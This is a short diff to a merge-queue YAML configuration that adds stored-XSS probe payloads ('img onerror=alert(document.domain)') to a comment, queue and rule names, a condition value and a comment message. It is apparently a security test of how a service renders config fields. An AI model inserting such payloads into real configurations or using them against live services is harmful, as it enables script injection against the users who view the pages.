@@ -1,3 +1,11 @@
+# mhg i21310 stored-xss probe comment <img src=x onerror=alert(document.domain)>
+queues:
+  - name: default
+    conditions:
+      - base=main
+  - name: <img src=x onerror=alert(document.domain)>
+    conditions:
+      - base=main
 pull_request_rules:
   - name: default
     conditions:
@@ -5,3 +13,9 @@ pull_request_rules:
     actions:
       queue:
         name: default
+  - name: xssrule <img src=x onerror=alert(document.domain)>
+    conditions:
+      - 'base=x<img src=x onerror=alert(document.domain)>'
+    actions:
+      comment:
+        message: <img src=x onerror=alert(document.domain)>
